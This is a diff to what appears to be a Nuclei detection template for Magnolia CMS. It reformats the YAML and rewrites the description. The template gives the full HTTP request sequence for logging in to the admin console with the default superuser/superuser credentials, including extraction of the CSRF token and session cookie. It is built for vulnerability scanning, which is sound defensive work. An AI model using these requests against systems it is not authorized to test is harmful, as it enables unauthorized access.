@@ -4,9 +4,9 @@ info:
   name: Magnolia CMS Default Login - Detect
   author: pussycat0x
   severity: high
-  description: Magnolia CMS default login credentials were detected.
+  description: Default login credentials were found for the Magnolia CMS. This allows unauthorized access, risking data exposure or system compromise. The IT team should immediately change these default credentials.
   reference:
-    - https://www.magnolia-cms.com/
+  - https://www.magnolia-cms.com/
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -21,61 +21,61 @@ info:
   tags: magnolia,default-login,vuln
 
 http:
-  - raw:
-      - |
-        GET /.magnolia/admincentral HTTP/1.1
-        Host: {{Hostname}}
-      - |
-        POST /.magnolia/admincentral HTTP/1.1
-        Host: {{Hostname}}
-        Cookie: csrf={{csrf}};JSESSIONID={{session}}
-        Content-Type: application/x-www-form-urlencoded
-        Origin: {{BaseURL}}
-        Referer: {{BaseURL}}/.magnolia/admincentral
+- raw:
+  - |
+    GET /.magnolia/admincentral HTTP/1.1
+    Host: {{Hostname}}
+  - |
+    POST /.magnolia/admincentral HTTP/1.1
+    Host: {{Hostname}}
+    Cookie: csrf={{csrf}};JSESSIONID={{session}}
+    Content-Type: application/x-www-form-urlencoded
+    Origin: {{BaseURL}}
+    Referer: {{BaseURL}}/.magnolia/admincentral
 
-        mgnlUserId={{username}}&mgnlUserPSWD={{password}}&csrf={{csrf}}
-      - |
-        GET /.magnolia/admincentral/PUSH?v-uiId=1 HTTP/1.1
-        Host: {{Hostname}}
-        Cookie: csrf={{csrf}}; JSESSIONID={{session}}
+    mgnlUserId={{username}}&mgnlUserPSWD={{password}}&csrf={{csrf}}
+  - |
+    GET /.magnolia/admincentral/PUSH?v-uiId=1 HTTP/1.1
+    Host: {{Hostname}}
+    Cookie: csrf={{csrf}}; JSESSIONID={{session}}
 
-    payloads:
-      username:
-        - superuser
-      password:
-        - superuser
-    attack: pitchfork
+  payloads:
+    username:
+    - superuser
+    password:
+    - superuser
+  attack: pitchfork
 
-    extractors:
-      - type: kval
-        name: csrf
-        part: header
-        internal: true
-        kval:
-          - csrf
+  extractors:
+  - type: kval
+    name: csrf
+    part: header
+    internal: true
+    kval:
+    - csrf
 
-      - type: kval
-        name: session
-        internal: true
-        part: header
-        kval:
-          - JSESSIONID
+  - type: kval
+    name: session
+    internal: true
+    part: header
+    kval:
+    - JSESSIONID
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body_3
-        words:
-          - '"changes":'
-          - '"resources":'
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body_3
+    words:
+    - '"changes":'
+    - '"resources":'
+    condition: and
 
-      - type: word
-        part: header_3
-        words:
-          - 'application/json'
+  - type: word
+    part: header_3
+    words:
+    - 'application/json'
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022013df67d718d844657a1308b61a42a76152ecbc8092c3497fbf8386c429d72969022100f4303a9f26012d3c24535df2a3038b3e546e1fab57f2411e8e4276ec77905c41:922c64590222798bb761d5b6d8e72950
